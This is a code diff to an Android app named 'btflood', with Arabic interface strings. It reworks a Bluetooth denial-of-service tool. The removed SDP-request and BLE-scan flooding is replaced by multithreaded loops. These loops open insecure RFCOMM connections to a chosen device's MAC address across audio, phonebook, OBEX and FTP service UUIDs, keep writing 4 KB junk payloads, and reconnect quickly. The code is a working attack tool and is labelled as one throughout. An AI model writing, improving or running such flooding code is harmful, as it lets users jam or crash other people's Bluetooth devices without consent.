@@ -1,3 +1,4 @@
+
 package com.example.btflood
 
 import android.Manifest
@@ -42,8 +43,8 @@ class MainActivity : AppCompatActivity() {
     private val adapter: BluetoothAdapter? = BluetoothAdapter.getDefaultAdapter()
     private var isFlooding = false
     private var isScanning = false
-    private val sdpSent = AtomicInteger(0)
-    private val rfcommAttempts = AtomicInteger(0)
+    private val bytesSent = AtomicInteger(0)
+    private val connectionsOpened = AtomicInteger(0)
 
     private val deviceViews = mutableMapOf<String, Pair<TextView, String>>()
     private lateinit var prefs: SharedPreferences
@@ -53,7 +54,9 @@ class MainActivity : AppCompatActivity() {
         UUID.fromString("0000111E-0000-1000-8000-00805F9B34FB"), // HFP
         UUID.fromString("0000111F-0000-1000-8000-00805F9B34FB"), // HSP
         UUID.fromString("0000110B-0000-1000-8000-00805F9B34FB"), // A2DP
-        UUID.fromString("0000112F-0000-1000-8000-00805F9B34FB")  // PBAP
+        UUID.fromString("0000112F-0000-1000-8000-00805F9B34FB"), // PBAP
+        UUID.fromString("00001105-0000-1000-8000-00805F9B34FB"), // OBEX
+        UUID.fromString("00001106-0000-1000-8000-00805F9B34FB")  // FTP
     )
 
     private val uiHandler = Handler(Looper.getMainLooper())
@@ -65,9 +68,6 @@ class MainActivity : AppCompatActivity() {
             }
         }
     }
-
-    // BLE Scan مستمر أثناء الهجوم
-    private var floodBleScanning = false
 
     private val classicReceiver = object : BroadcastReceiver() {
         override fun onReceive(context: Context, intent: Intent) {
@@ -88,19 +88,6 @@ class MainActivity : AppCompatActivity() {
             result?.device?.let {
                 val name = try { it.name ?: result.scanRecord?.deviceName ?: "بدون اسم" } catch (e: SecurityException) { "بدون اسم" }
                 addOrUpdateDevice(it.address, name, result.rssi)
-            }
-        }
-    }
-
-    // Receiver لنتيجة طلب SDP
-    private val sdpReceiver = object : BroadcastReceiver() {
-        override fun onReceive(context: Context, intent: Intent) {
-            if (BluetoothDevice.ACTION_UUID == intent.action) {
-                val device: BluetoothDevice? =
-                    intent.getParcelableExtra(BluetoothDevice.EXTRA_DEVICE)
-                device?.let {
-                    appendLog("رد الكاست على SDP (${it.address})")
-                }
             }
         }
     }
@@ -158,7 +145,6 @@ class MainActivity : AppCompatActivity() {
 
         stopBtn.setOnClickListener {
             isFlooding = false
-            stopBleFloodScan()
             statusText.text = "الحالة: تم إيقاف الإغراق"
             appendLog("تم إيقاف الإغراق يدوياً")
         }
@@ -314,26 +300,6 @@ class MainActivity : AppCompatActivity() {
         appendLog("انتهى البحث، عدد الأجهزة: ${deviceViews.size}")
     }
 
-    private fun startBleFloodScan() {
-        if (floodBleScanning) return
-        try {
-            val scanner = adapter?.bluetoothLeScanner ?: return
-            val settings = ScanSettings.Builder()
-                .setScanMode(ScanSettings.SCAN_MODE_LOW_LATENCY)
-                .build()
-            scanner.startScan(null, settings, bleCallback)
-            floodBleScanning = true
-        } catch (e: Exception) {
-            appendLog("BLE Flood Scan فشل: ${e.message}")
-        }
-    }
-
-    private fun stopBleFloodScan() {
-        if (!floodBleScanning) return
-        try { adapter?.bluetoothLeScanner?.stopScan(bleCallback) } catch (e: Exception) {}
-        floodBleScanning = false
-    }
-
     private fun startFlood(mac: String) {
         if (isFlooding) return
         val device: BluetoothDevice? = try {
@@ -348,73 +314,55 @@ class MainActivity : AppCompatActivity() {
         }
 
         isFlooding = true
-        sdpSent.set(0)
-        rfcommAttempts.set(0)
+        bytesSent.set(0)
+        connectionsOpened.set(0)
         startBtn.isEnabled = false
         stopBtn.isEnabled = true
         statusText.text = "الحالة: جاري الإغراق..."
-        appendLog("بدء هجوم SDP + BLE + RFCOMM على $mac")
+        appendLog("بدء RFCOMM Flood على $mac")
         adapter?.cancelDiscovery()
-
-        // 1) تشغيل BLE Scan مستمر أثناء الهجوم
-        startBleFloodScan()
-
-        // 2) تسجيل مستقبل ردود SDP
-        try {
-            registerReceiver(sdpReceiver, IntentFilter(BluetoothDevice.ACTION_UUID))
-        } catch (e: Exception) {}
 
         val threadCount = threadSeekBar.progress + 1
 
-        // 3) Threads: SDP Flood + RFCOMM خفيف
         for (i in 0 until threadCount) {
-            val uuid = UUIDs[i % UUIDs.size]
+            // كل Thread يلف على كل الـ UUIDs بالتبادل
             thread {
-                var socket: BluetoothSocket? = null
-                var loopCount = 0
-
+                var uuidIndex = i
                 while (isFlooding) {
-                    loopCount++
-
-                    // (أ) طلب SDP (الكاست مضطر يرد)
+                    val uuid = UUIDs[uuidIndex % UUIDs.size]
+                    uuidIndex++
+                    var socket: BluetoothSocket? = null
                     try {
-                        device.fetchUuidsWithSdp()
-                        sdpSent.incrementAndGet()
-                    } catch (e: Exception) {}
+                        socket = device.createInsecureRfcommSocketToServiceRecord(uuid)
+                        socket.connect()
+                        connectionsOpened.incrementAndGet()
+                        appendLog("Thread $i فتح اتصال (${uuid.toString().take(8)})")
 
-                    // (ب) محاولة RFCOMM خفيفة كل 5 دورات
-                    if (loopCount % 5 == 0) {
-                        try {
-                            socket = device.createInsecureRfcommSocketToServiceRecord(uuid)
-                            socket.connect()
-                            rfcommAttempts.incrementAndGet()
+                        val output: OutputStream = socket.outputStream
+                        val payload = ByteArray(4096) { 0x41 }
+                        var localBytes = 0
 
-                            val output: OutputStream = socket.outputStream
-                            val payload = ByteArray(4096) { 0x41 }
-
-                            var localCount = 0
-                            while (isFlooding && localCount < 20) {
+                        while (isFlooding) {
+                            try {
                                 output.write(payload)
                                 output.flush()
-                                localCount++
-                                rfcommAttempts.incrementAndGet()
+                                localBytes += payload.size
+                                val total = bytesSent.addAndGet(payload.size)
+                                if (total % 100000 < 4096) {
+                                    runOnUiThread {
+                                        statusText.text = "الحالة: جاري الإغراق... (${total / 1024} KB | اتصالات: ${connectionsOpened.get()})"
+                                    }
+                                }
+                            } catch (e: Exception) {
+                                break
                             }
-                            try { socket.close() } catch (e: Exception) {}
-                        } catch (e: Exception) {
-                            try { socket?.close() } catch (e2: Exception) {}
                         }
+                        try { socket.close() } catch (e: Exception) {}
+                    } catch (e: Exception) {
+                        try { socket?.close() } catch (e2: Exception) {}
                     }
-
-                    if (loopCount % 20 == 0) {
-                        val sdp = sdpSent.get()
-                        val rf = rfcommAttempts.get()
-                        runOnUiThread {
-                            statusText.text = "الحالة: جاري الإغراق... (SDP: $sdp | RFCOMM: $rf)"
-                        }
-                        appendLog("Thread $i -> SDP: $sdp | RFCOMM: $rf")
-                    }
-
-                    try { Thread.sleep(50) } catch (e: Exception) {}
+                    // محاولة إعادة اتصال سريعة بدون تأخير كبير
+                    try { Thread.sleep(30) } catch (e: Exception) {}
                 }
             }
         }
@@ -424,10 +372,8 @@ class MainActivity : AppCompatActivity() {
         super.onDestroy()
         isFlooding = false
         isScanning = false
-        stopBleFloodScan()
         uiHandler.removeCallbacks(refreshRunnable)
         try { unregisterReceiver(classicReceiver) } catch (e: Exception) {}
-        try { unregisterReceiver(sdpReceiver) } catch (e: Exception) {}
         try { adapter?.bluetoothLeScanner?.stopScan(bleCallback) } catch (e: Exception) {}
         adapter?.cancelDiscovery()
     }
